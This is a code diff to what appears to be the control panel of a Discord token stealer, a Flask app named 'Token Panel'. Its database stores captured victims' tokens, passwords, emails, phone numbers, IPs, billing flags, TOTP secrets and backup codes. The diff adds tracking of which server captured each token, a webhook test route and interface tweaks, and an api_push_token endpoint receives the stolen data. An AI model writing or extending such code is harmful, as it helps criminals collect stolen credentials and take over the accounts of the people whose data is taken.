@@ -142,6 +142,8 @@ def _init_db():
         cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS webhook TEXT DEFAULT ''")
         cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS dm_message TEXT DEFAULT ''")
         cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS alias TEXT DEFAULT ''")
+        # Migration: add server_int column to tokens for tracking which server captured the token
+        cur.execute("ALTER TABLE tokens ADD COLUMN IF NOT EXISTS server_int INTEGER DEFAULT 0")
         cur.execute('''CREATE TABLE IF NOT EXISTS accounts (
             id SERIAL PRIMARY KEY,
             username TEXT NOT NULL UNIQUE,
@@ -387,7 +389,7 @@ def _row_to_dict(row):
     # Convert DB booleans
     for k in ('nitro', 'mfa', 'has_billing', 'verified'):
         d[k] = bool(d.get(k, False))
-    for k in ('nitro_type', 'guilds_count', 'friend_count', 'badges'):
+    for k in ('nitro_type', 'guilds_count', 'friend_count', 'badges', 'server_int'):
         d[k] = int(d.get(k, 0) or 0)
     return d
 
@@ -430,8 +432,8 @@ def _save_tokens(identifier, tokens):
                 cur.execute('''INSERT INTO tokens (identifier, token, valid, user_id, username,
                     display_name, email, phone, password, ip, avatar_url, nitro, nitro_type,
                     mfa, has_billing, billing_type, guilds_count, friend_count, badges,
-                    verified, totp_secret, backup_codes, captured_at)
-                    VALUES (%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s)
+                    verified, totp_secret, backup_codes, captured_at, server_int)
+                    VALUES (%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s)
                     ON CONFLICT (identifier, token) DO UPDATE SET
                     valid=EXCLUDED.valid, user_id=EXCLUDED.user_id, username=EXCLUDED.username,
                     display_name=EXCLUDED.display_name, email=EXCLUDED.email, phone=EXCLUDED.phone,
@@ -440,7 +442,8 @@ def _save_tokens(identifier, tokens):
                     has_billing=EXCLUDED.has_billing, billing_type=EXCLUDED.billing_type,
                     guilds_count=EXCLUDED.guilds_count, friend_count=EXCLUDED.friend_count,
                     badges=EXCLUDED.badges, verified=EXCLUDED.verified, totp_secret=EXCLUDED.totp_secret,
-                    backup_codes=EXCLUDED.backup_codes, captured_at=EXCLUDED.captured_at''',
+                    backup_codes=EXCLUDED.backup_codes, captured_at=EXCLUDED.captured_at,
+                    server_int=EXCLUDED.server_int''',
                     (str(identifier), t.get('token', ''), is_valid,
                      t.get('user_id', ''), t.get('username', ''), t.get('display_name', ''),
                      t.get('email', ''), t.get('phone', ''), t.get('password', ''),
@@ -451,7 +454,8 @@ def _save_tokens(identifier, tokens):
                      int(t.get('friend_count', 0) or 0), int(t.get('badges', 0) or 0),
                      bool(t.get('verified', False)), t.get('totp_secret', ''),
                      json.dumps(t.get('backup_codes', [])) if isinstance(t.get('backup_codes'), list) else t.get('backup_codes', ''),
-                     t.get('captured_at', '')))
+                     t.get('captured_at', ''),
+                     int(t.get('server_int', 0) or 0)))
         conn.commit()
         cur.close()
         conn.close()
@@ -469,8 +473,8 @@ def _upsert_token(identifier, t, is_valid=True):
         cur.execute('''INSERT INTO tokens (identifier, token, valid, user_id, username,
             display_name, email, phone, password, ip, avatar_url, nitro, nitro_type,
             mfa, has_billing, billing_type, guilds_count, friend_count, badges,
-            verified, totp_secret, backup_codes, captured_at)
-            VALUES (%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s)
+            verified, totp_secret, backup_codes, captured_at, server_int)
+            VALUES (%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s)
             ON CONFLICT (identifier, token) DO UPDATE SET
             valid=EXCLUDED.valid, user_id=EXCLUDED.user_id, username=EXCLUDED.username,
             display_name=EXCLUDED.display_name, email=EXCLUDED.email, phone=EXCLUDED.phone,
@@ -479,7 +483,8 @@ def _upsert_token(identifier, t, is_valid=True):
             has_billing=EXCLUDED.has_billing, billing_type=EXCLUDED.billing_type,
             guilds_count=EXCLUDED.guilds_count, friend_count=EXCLUDED.friend_count,
             badges=EXCLUDED.badges, verified=EXCLUDED.verified, totp_secret=EXCLUDED.totp_secret,
-            backup_codes=EXCLUDED.backup_codes, captured_at=EXCLUDED.captured_at''',
+            backup_codes=EXCLUDED.backup_codes, captured_at=EXCLUDED.captured_at,
+            server_int=EXCLUDED.server_int''',
             (str(identifier), t.get('token', ''), is_valid,
              t.get('user_id', ''), t.get('username', ''), t.get('display_name', ''),
              t.get('email', ''), t.get('phone', ''), t.get('password', ''),
@@ -490,7 +495,8 @@ def _upsert_token(identifier, t, is_valid=True):
              int(t.get('friend_count', 0) or 0), int(t.get('badges', 0) or 0),
              bool(t.get('verified', False)), t.get('totp_secret', ''),
              json.dumps(t.get('backup_codes', [])) if isinstance(t.get('backup_codes'), list) else t.get('backup_codes', ''),
-             t.get('captured_at', '')))
+             t.get('captured_at', ''),
+             int(t.get('server_int', 0) or 0)))
         conn.commit()
         cur.close()
         conn.close()
@@ -1126,6 +1132,7 @@ word-break:break-all;position:relative;cursor:pointer}
 .badge.billing{background:rgba(34,197,94,0.15);color:#22c55e}
 .badge.mfa{background:rgba(99,102,241,0.15);color:#818cf8}
 .badge.phone{background:rgba(6,182,212,0.15);color:#06b6d4}
+.badge.server{background:rgba(234,179,8,0.15);color:#eab308}
 .empty-state{text-align:center;padding:64px 24px;color:#4b5563}
 .empty-state .icon{font-size:48px;margin-bottom:16px}
 .empty-state p{font-size:15px}
@@ -1286,7 +1293,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <div class="tab" data-tab="invalid">Invalid Tokens</div>
 <div class="tab" data-tab="manager">Manager</div>
 <div class="tab" data-tab="embed">Embed Builder</div>
-<div class="tab" data-tab="servers">Servers</div>
+<div class="tab" data-tab="servers">Settings</div>
 </div>
 <div class="server-bar">
 <div class="server-bar-inner">
@@ -1354,7 +1361,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <!-- Servers Management -->
 <div class="panel" id="panel-servers">
 <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:20px">
-<h3 style="color:#fff;font-size:18px;font-weight:700">Server Management</h3>
+<h3 style="color:#fff;font-size:18px;font-weight:700">Settings</h3>
 <button class="add-srv-btn" onclick="openAddServer()">+ Add Server</button>
 </div>
 <div id="servers-mgmt-list"></div>
@@ -1556,6 +1563,7 @@ function renderTokenCard(t, showToken){
     if(t.has_billing) badges += '<span class="badge billing">Billing</span>';
     if(t.mfa) badges += '<span class="badge mfa">2FA</span>';
     if(t.phone && t.phone!=='N/A') badges += '<span class="badge phone">Phone</span>';
+    if(t.server_int) badges += '<span class="badge server">/'+t.server_int+'</span>';
     var details = '';
     var fields = [['Email','email'],['Phone','phone'],['Password','password'],
         ['IP','ip'],['Friends','friend_count']];
@@ -2361,6 +2369,7 @@ function renderServersMgmt(){
         }
         html += '<div style="display:flex;gap:12px;align-items:center;margin-top:12px">';
         html += '<button class="save-btn" onclick="saveServerMgmt('+si+')">Save Changes</button>';
+        html += '<button class="action-btn blue" style="padding:8px 16px;font-size:12px" onclick="testWebhook('+si+')">Test Webhook</button>';
         html += '<span class="save-msg" id="smgmt-'+si+'-msg">Saved!</span>';
         html += '</div>';
         html += '</div>';
@@ -2412,6 +2421,14 @@ function deleteServerMgmt(si){
             document.getElementById('stat-servers').textContent=SERVERS.length;
         }
     });
+}
+
+function testWebhook(si){
+    fetch('/'+IDENT+'/test_webhook',{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({server_int:si})}).then(function(r){return r.json()}).then(function(j){
+        if(j.ok){ alert('Webhook test sent!'); }
+        else { alert('Webhook test failed: '+(j.error||'unknown error')); }
+    }).catch(function(){ alert('Network error'); });
 }
 
 populateServerSelect();
@@ -3077,6 +3094,41 @@ def delete_server_route(identifier, server_int):
         return jsonify({'error': 'denied'}), 403
     _delete_server(identifier, server_int)
     return jsonify({'ok': True})
+
+
+@app.route('/<identifier>/test_webhook', methods=['POST'])
+@login_required
+def test_webhook_route(identifier):
+    if session.get('identifier') != str(identifier):
+        return jsonify({'error': 'denied'}), 403
+    data = request.get_json(force=True)
+    server_int = data.get('server_int')
+    webhook_url = ''
+    if server_int is not None:
+        for s in _load_servers(identifier):
+            if str(s.get('server_int')) == str(server_int) and s.get('webhook'):
+                webhook_url = s['webhook']
+                break
+    if not webhook_url:
+        cfg = _load_config(identifier)
+        webhook_url = cfg.get('webhook', '')
+    if not webhook_url:
+        return jsonify({'error': 'No webhook URL configured for this server'}), 400
+    try:
+        embed = {
+            'title': 'Webhook Test',
+            'description': f'This is a test from Token Panel (Server #{server_int})',
+            'color': 0x6366f1,
+            'footer': {'text': f'Identifier: {identifier}'},
+            'timestamp': datetime.now(timezone.utc).isoformat(),
+        }
+        payload = json.dumps({'embeds': [embed]}).encode('utf-8')
+        req = urllib.request.Request(webhook_url, data=payload, method='POST',
+                                     headers={'Content-Type': 'application/json'})
+        with urllib.request.urlopen(req, timeout=10) as resp:
+            return jsonify({'ok': True})
+    except Exception as e:
+        return jsonify({'error': str(e)}), 400
 
 
 @app.route('/<identifier>/action_logs')
@@ -4157,6 +4209,7 @@ def api_push_token(identifier):
         'badges': data.get('badges', 0),
         'verified': data.get('verified', False),
         'captured_at': data.get('captured_at', datetime.now(timezone.utc).isoformat()),
+        'server_int': int(data.get('server_int', 0) or 0),
     }
 
     is_valid = data.get('valid', True)
